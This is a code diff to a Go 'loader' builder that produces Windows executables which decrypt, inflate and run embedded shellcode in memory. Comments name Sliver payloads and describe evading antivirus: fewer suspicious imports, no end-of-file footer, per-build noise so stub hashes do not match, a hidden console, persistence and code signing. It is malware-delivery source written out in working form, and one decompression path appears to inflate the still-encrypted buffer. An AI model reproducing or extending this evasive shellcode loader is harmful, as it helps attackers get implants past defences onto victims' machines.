@@ -3,6 +3,7 @@ package loader
 import (
 	"bytes"
 	"context"
+	"embed"
 	"encoding/base64"
 	"encoding/binary"
 	"fmt"
@@ -103,6 +104,55 @@ __asm__(
 `
 }
 
+// Vendored miniz inflate (see miniz/README.md): copied into the MinGW build dir
+// so the stub can inflate a deflated payload without zlib.
+//
+//go:embed miniz/*.h miniz/miniz_tinfl.c
+var minizFS embed.FS
+
+// writeMiniz copies the vendored miniz sources into dir (headers + tinfl).
+func writeMiniz(dir string) error {
+	entries, err := minizFS.ReadDir("miniz")
+	if err != nil {
+		return err
+	}
+	for _, e := range entries {
+		if e.IsDir() {
+			continue
+		}
+		data, err := minizFS.ReadFile("miniz/" + e.Name())
+		if err != nil {
+			return err
+		}
+		if err := os.WriteFile(filepath.Join(dir, e.Name()), data, 0o644); err != nil {
+			return err
+		}
+	}
+	return nil
+}
+
+// overlayTrailer is the PE-overlay trailer appended after the stub:
+//
+//	XOR(blob) || u64le(len(blob)) [|| u64le(rawLen)] || magic8
+//
+// blob is the deflated payload (v2, `opts.compressed`) or the plain payload (v1).
+func overlayTrailer(opts Options) []byte {
+	blob := opts.embedBlob
+	if blob == nil {
+		blob = xorCopy(opts.Payload, combinedXORKey(opts))
+	}
+	trailer := append([]byte(nil), blob...)
+	sz := make([]byte, 8)
+	binary.LittleEndian.PutUint64(sz, uint64(len(blob)))
+	trailer = append(trailer, sz...)
+	if opts.compressed {
+		raw := make([]byte, 8)
+		binary.LittleEndian.PutUint64(raw, uint64(opts.rawLen))
+		trailer = append(trailer, raw...)
+	}
+	return append(trailer, overlayMagic(opts)...)
+}
+
 func buildWindowsC(opts Options) (*Result, error) {
 	cc, err := lookMingw(opts.GOARCH)
 	if err != nil {
@@ -121,17 +171,47 @@ func buildWindowsC(opts Options) (*Result, error) {
 		noise = []byte{0}
 	}
 	var src string
-	// Windows MinGW always uses PE-overlay packing (not .incbin into .rdata):
-	// large Sliver blobs in .rdata caused DEP/0xc0000005. DiskDLL drops a
-	// sibling DLL (AV often quarantines); default mem mode runs shellcode
-	// from the overlay in-process with no disk write.
-	if opts.DiskDLL {
+	// Payload packing:
+	//   section — .incbin blob in .rdata (default): no PE overlay, no EOF footer,
+	//             no CreateFileW/ReadFile/SetFilePointer in the import table.
+	//   overlay — legacy appended trailer (kept for the DLL-drop host and as a
+	//             fallback if a target misbehaves with the section variant).
+	// The blob is always copied into VirtualAlloc'd memory before it is executed;
+	// .rdata is never written to and never executed (an earlier in-place decode
+	// there is what produced 0xc0000005/DEP reports).
+	section := !opts.DiskDLL && opts.EmbedMode != "overlay"
+	switch {
+	case opts.DiskDLL:
 		src = windowsDiskDLLSource(opts)
-	} else {
+	case section:
+		src = windowsMemSectionSource(opts)
+	default:
 		src = windowsMemOverlaySource(opts)
 	}
 	if err := os.WriteFile(filepath.Join(dir, "main.c"), []byte(src), 0o644); err != nil {
 		return nil, err
+	}
+	if section {
+		// .incbin inputs: the XOR'd (deflated) payload and the per-build noise.
+		blob := opts.embedBlob
+		if blob == nil {
+			blob = xorCopy(opts.Payload, combinedXORKey(opts))
+		}
+		if err := os.WriteFile(filepath.Join(dir, "cfg.dat"), blob, 0o600); err != nil {
+			return nil, err
+		}
+		noiseFile := noise
+		if len(noiseFile) > 1536 {
+			noiseFile = noiseFile[:1536]
+		}
+		if err := os.WriteFile(filepath.Join(dir, "n.bin"), noiseFile, 0o600); err != nil {
+			return nil, err
+		}
+	}
+	if opts.compressed {
+		if err := writeMiniz(dir); err != nil {
+			return nil, err
+		}
 	}
 
 	outPath := filepath.Join(dir, "loader.exe")
@@ -140,8 +220,11 @@ func buildWindowsC(opts Options) (*Result, error) {
 	args := []string{
 		"-std=gnu17", "-Os", "-s", "-fno-ident",
 		"-o", outPath, "main.c",
-		"-lkernel32", "-luser32", "-ladvapi32", "-lshell32", "-lole32", "-luuid",
 	}
+	if opts.compressed {
+		args = append(args, "miniz_tinfl.c")
+	}
+	args = append(args, "-lkernel32", "-luser32", "-ladvapi32", "-lshell32", "-lole32", "-luuid")
 	// Retain noise/stub bytes so two builds do not share a stub hash.
 	// No --gc-sections: overlay hosts keep per-build noise arrays.
 	// Console subsystem (no -mwindows): GUI subsystem correlated with
@@ -171,24 +254,21 @@ func buildWindowsC(opts Options) (*Result, error) {
 	if len(bin) == 0 {
 		return nil, fmt.Errorf("compiler produced an empty file")
 	}
-	// Per-build PE identity + overlay: pad || XOR(payload) || u64le(len) || magic8
+	// Per-build PE identity. Section packing (default) leaves no appended data at
+	// all: the payload lives inside .rdata, so the file ends exactly where the
+	// last section ends. Overlay packing keeps the legacy
+	// pad || XOR(blob) || u64le(len) [|| u64le(rawLen)] || magic8 trailer.
 	bin = scramblePEIdentity(bin)
-	padN := 32 + int(binary.LittleEndian.Uint16(randBytes(2)))%2048
-	bin = append(bin, randBytes(padN)...)
-	xorPayload := xorCopy(opts.Payload, combinedXORKey(opts))
-	magic := overlayMagic(opts)
-	var trailer []byte
-	trailer = append(trailer, xorPayload...)
-	sz := make([]byte, 8)
-	binary.LittleEndian.PutUint64(sz, uint64(len(xorPayload)))
-	trailer = append(trailer, sz...)
-	trailer = append(trailer, magic...)
-	bin = append(bin, trailer...)
-	// osslsigncode 8-byte-aligns the Authenticode cert table and inserts
-	// 0..7 pad bytes after the trailer. Keep the pre-sign length aligned
-	// so cert_off lands immediately after magic (extract also scans back).
-	for len(bin)%8 != 0 {
-		bin = append(bin, 0)
+	if !section {
+		padN := 32 + int(binary.LittleEndian.Uint16(randBytes(2)))%2048
+		bin = append(bin, randBytes(padN)...)
+		bin = append(bin, overlayTrailer(opts)...)
+		// osslsigncode 8-byte-aligns the Authenticode cert table and inserts
+		// 0..7 pad bytes after the trailer. Keep the pre-sign length aligned
+		// so cert_off lands immediately after magic (extract also scans back).
+		for len(bin)%8 != 0 {
+			bin = append(bin, 0)
+		}
 	}
 
 	wantSign := opts.GOOS == "windows"
@@ -213,6 +293,10 @@ func buildWindowsC(opts Options) (*Result, error) {
 	if opts.DiskDLL {
 		engine = "mingw-c-dll"
 	}
+	packing := "section"
+	if !section {
+		packing = "overlay"
+	}
 	res := &Result{
 		Filename:    Filename(opts.Name, opts.GOOS),
 		DataB64:     base64.StdEncoding.EncodeToString(bin),
@@ -223,6 +307,7 @@ func buildWindowsC(opts Options) (*Result, error) {
 		Persistence: opts.Persistence,
 		PayloadSize: len(opts.Payload),
 		Engine:      engine,
+		Packing:     packing,
 		Signed:      signerCN != "",
 		SignerCN:    signerCN,
 	}
@@ -547,6 +632,131 @@ int main(void) {
 `
 }
 
+// windowsMemSectionSource packs the payload inside .rdata (.incbin) instead of
+// appending a PE overlay: nothing follows the last section, there is no EOF
+// footer to scan for, and the stub needs no CreateFileW / ReadFile /
+// SetFilePointer (fewer suspicious imports, smaller stub). The XOR'd (deflated)
+// blob is copied into VirtualAlloc'd memory before it is touched, so the
+// read-only image page is never written and never executed.
+func windowsMemSectionSource(opts Options) string {
+	hide := bool01(opts.HideConsole)
+	key := combinedXORKey(opts)
+	blob := opts.embedBlob
+	if blob == nil {
+		blob = xorCopy(opts.Payload, combinedXORKey(opts))
+	}
+	xorDecl := "static const unsigned char xor_key[] = " + cByteLit([]byte(key)) + ";\n"
+	noise := opts.Noise
+	if len(noise) == 0 {
+		noise = []byte{0}
+	}
+	if len(noise) > 1536 {
+		noise = noise[:1536]
+	}
+	deflateDecl := "#define HAVE_DEFLATE 0\n"
+	rawDecl := ""
+	if opts.compressed {
+		deflateDecl = "#include \"miniz.h\"\n\n#define HAVE_DEFLATE 1\n"
+		rawDecl = "#define RAW_N " + strconv.Itoa(opts.rawLen) + "\n"
+	}
+	blobDecl := cIncbinDecl("blob", "cfg.dat")
+	noiseDecl := cIncbinDecl("noise", "n.bin")
+	return `#define WIN32_LEAN_AND_MEAN
+#include <windows.h>
+#include <wchar.h>
+
+#define HIDE_CONSOLE ` + hide + `
+#define BLOB_N ` + strconv.Itoa(len(blob)) + `
+` + rawDecl + deflateDecl + `
+` + xorDecl + windowsPersistC(opts) + `
+` + blobDecl + noiseDecl + `static volatile unsigned char noise_keep;
+
+static DWORD WINAPI mem_start(LPVOID p) {
+	((void (*)(void))p)();
+	return 0;
+}
+
+/* Copy the packed blob out of .rdata, XOR it, and inflate when the build
+ * deflated it. Returns RW memory the caller protects and executes. */
+static unsigned char *unpack(DWORD *out_n) {
+	unsigned char *buf;
+	DWORD i, ks = (DWORD)sizeof(xor_key);
+	if (ks == 0 || BLOB_N == 0)
+		return NULL;
+	buf = (unsigned char *)VirtualAlloc(NULL, BLOB_N, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+	if (!buf)
+		return NULL;
+	for (i = 0; i < BLOB_N; i++)
+		buf[i] = (unsigned char)(blob[i] ^ xor_key[i % ks]);
+#if HAVE_DEFLATE
+	{
+		unsigned char *raw = (unsigned char *)VirtualAlloc(NULL, RAW_N, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+		size_t got;
+		if (!raw) {
+			VirtualFree(buf, 0, MEM_RELEASE);
+			return NULL;
+		}
+		got = tinfl_decompress_mem_to_mem(raw, (size_t)RAW_N, buf, (size_t)BLOB_N, TINFL_FLAG_USING_NON_WRAPPING_OUTPUT_BUF);
+		VirtualFree(buf, 0, MEM_RELEASE);
+		if (got != (size_t)RAW_N) {
+			VirtualFree(raw, 0, MEM_RELEASE);
+			return NULL;
+		}
+		*out_n = (DWORD)RAW_N;
+		return raw;
+	}
+#else
+	*out_n = (DWORD)BLOB_N;
+	return buf;
+#endif
+}
+
+int main(void) {
+	unsigned char *plain;
+	DWORD n = 0, old = 0, noise_n;
+	HANDLE th;
+
+	/* .incbin arrays are incomplete types: length comes from the end symbol. */
+	noise_n = (DWORD)(noise_end - noise);
+	noise_keep = noise[0];
+	if (noise_n > 1)
+		noise_keep ^= noise[(xor_key[0] + 1) % (noise_n - 1)];
+
+#if HIDE_CONSOLE
+	{
+		HWND w = GetConsoleWindow();
+		if (w)
+			ShowWindow(w, SW_HIDE);
+		FreeConsole();
+	}
+#endif
+
+	persist();
+
+	plain = unpack(&n);
+	if (!plain || n == 0)
+		return 2;
+	if (!VirtualProtect(plain, n, PAGE_EXECUTE_READWRITE, &old)) {
+		VirtualFree(plain, 0, MEM_RELEASE);
+		return 3;
+	}
+	FlushInstructionCache(GetCurrentProcess(), plain, n);
+	th = CreateThread(NULL, 8u << 20, mem_start, (LPVOID)plain, STACK_SIZE_PARAM_IS_A_RESERVATION, NULL);
+	if (!th)
+		th = CreateThread(NULL, 8u << 20, mem_start, (LPVOID)plain, 0, NULL);
+	if (!th) {
+		((void (*)(void))plain)();
+		for (;;)
+			Sleep(0xFFFFFFFFu);
+		return 4;
+	}
+	WaitForSingleObject(th, INFINITE);
+	CloseHandle(th);
+	return 0;
+}
+`
+}
+
 // windowsMemOverlaySource is the AV-facing host: same PE-overlay packing as
 // DiskDLL, but the payload is treated as shellcode and run in-process
 // (VirtualProtect + CreateThread). Nothing is written next to the EXE, so
@@ -566,17 +776,54 @@ func windowsMemOverlaySource(opts Options) string {
 	}
 	noiseDecl := "static volatile unsigned char noise[] = " + cByteLit(noise) + ";\n" +
 		"static volatile unsigned char noise_keep;\n"
+	// Payload is stored deflated (Go compress/flate, raw) and inflated in memory
+	// with the vendored miniz tinfl when the build compressed it.
+	deflateDecl := ""
+	footerMagicOff := "8"
+	footerLen := "16"
+	if opts.compressed {
+		deflateDecl = `#include "miniz.h"
+
+#define HAVE_DEFLATE 1
+#define RAW_LEN_DECL
+`
+		footerMagicOff = "16"
+		footerLen = "24"
+	} else {
+		deflateDecl = "#define HAVE_DEFLATE 0\n"
+	}
 	return `#define WIN32_LEAN_AND_MEAN
 #include <windows.h>
 #include <wchar.h>
 
 #define HIDE_CONSOLE ` + hide + `
+#define FOOT_N ` + footerLen + `
+#define FOOT_MAGIC_OFF ` + footerMagicOff + `
 
+` + deflateDecl + `
 ` + xorDecl + magicDecl + noiseDecl + windowsPersistC(opts) + `
 static DWORD WINAPI mem_start(LPVOID p) {
 	((void (*)(void))p)();
 	return 0;
 }
+
+#if HAVE_DEFLATE
+static unsigned char *inflate_alloc(const unsigned char *src, DWORD src_n, DWORD raw_n) {
+	unsigned char *out;
+	size_t got;
+	if (src_n == 0 || raw_n == 0 || raw_n > 0x10000000u)
+		return NULL;
+	out = (unsigned char *)VirtualAlloc(NULL, raw_n, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+	if (!out)
+		return NULL;
+	got = tinfl_decompress_mem_to_mem(out, (size_t)raw_n, src, (size_t)src_n, TINFL_FLAG_USING_NON_WRAPPING_OUTPUT_BUF);
+	if (got != (size_t)raw_n) {
+		VirtualFree(out, 0, MEM_RELEASE);
+		return NULL;
+	}
+	return out;
+}
+#endif
 
 static int seek_abs(HANDLE f, ULONGLONG off) {
 	LONG hi = (LONG)(off >> 32);
@@ -632,10 +879,10 @@ static ULONGLONG overlay_region_end(HANDLE f, ULONGLONG file_n) {
 static unsigned char *extract_overlay(const wchar_t *self, DWORD *out_n) {
 	HANDLE f;
 	LARGE_INTEGER sz;
-	unsigned char foot[16];
+	unsigned char foot[FOOT_N];
 	unsigned char *enc, *plain;
 	DWORD n, rd, i, ks;
-	ULONGLONG payload_n, tail, file_n;
+	ULONGLONG payload_n, raw_n, tail, file_n;
 	if (out_n) *out_n = 0;
 	f = CreateFileW(self, GENERIC_READ, FILE_SHARE_READ, NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
 	if (f == INVALID_HANDLE_VALUE)
@@ -654,13 +901,14 @@ static unsigned char *extract_overlay(const wchar_t *self, DWORD *out_n) {
 		DWORD pad;
 		int matched = 0;
 		payload_n = 0;
+		raw_n = 0;
 		for (pad = 0; pad < 16; pad++) {
-			if (tail < (ULONGLONG)16 + pad)
+			if (tail < (ULONGLONG)FOOT_N + pad)
 				break;
-			if (!seek_abs(f, tail - 16 - pad) || !ReadFile(f, foot, 16, &rd, NULL) || rd != 16)
+			if (!seek_abs(f, tail - FOOT_N - pad) || !ReadFile(f, foot, FOOT_N, &rd, NULL) || rd != FOOT_N)
 				continue;
 			for (i = 0; i < 8; i++) {
-				if (foot[8 + i] != overlay_magic[i])
+				if (foot[FOOT_MAGIC_OFF + i] != overlay_magic[i])
 					break;
 			}
 			if (i != 8)
@@ -669,9 +917,15 @@ static unsigned char *extract_overlay(const wchar_t *self, DWORD *out_n) {
 				| ((ULONGLONG)foot[4] << 32) | ((ULONGLONG)foot[5] << 40) | ((ULONGLONG)foot[6] << 48) | ((ULONGLONG)foot[7] << 56);
 			if (payload_n == 0 || payload_n > 0x10000000ULL)
 				continue;
-			if (tail < payload_n + 16 + pad)
+			raw_n = (ULONGLONG)foot[8] | ((ULONGLONG)foot[9] << 8) | ((ULONGLONG)foot[10] << 16) | ((ULONGLONG)foot[11] << 24)
+				| ((ULONGLONG)foot[12] << 32) | ((ULONGLONG)foot[13] << 40) | ((ULONGLONG)foot[14] << 48) | ((ULONGLONG)foot[15] << 56);
+#if HAVE_DEFLATE
+			if (raw_n == 0 || raw_n > 0x10000000ULL)
 				continue;
-			if (!seek_abs(f, tail - 16 - pad - payload_n))
+#endif
+			if (tail < payload_n + FOOT_N + pad)
+				continue;
+			if (!seek_abs(f, tail - FOOT_N - pad - payload_n))
 				continue;
 			matched = 1;
 			break;
@@ -701,8 +955,20 @@ static unsigned char *extract_overlay(const wchar_t *self, DWORD *out_n) {
 	}
 	for (i = 0; i < n; i++)
 		plain[i] = (unsigned char)(enc[i] ^ xor_key[i % ks]);
+#if HAVE_DEFLATE
+	{
+		unsigned char *raw = inflate_alloc(enc, n, (DWORD)raw_n);
+		VirtualFree(enc, 0, MEM_RELEASE);
+		if (!raw)
+			return NULL;
+		n = (DWORD)raw_n;
+		if (out_n) *out_n = n;
+		return raw;
+	}
+#else
 	if (out_n) *out_n = n;
 	return plain;
+#endif
 }
 
 int main(void) {
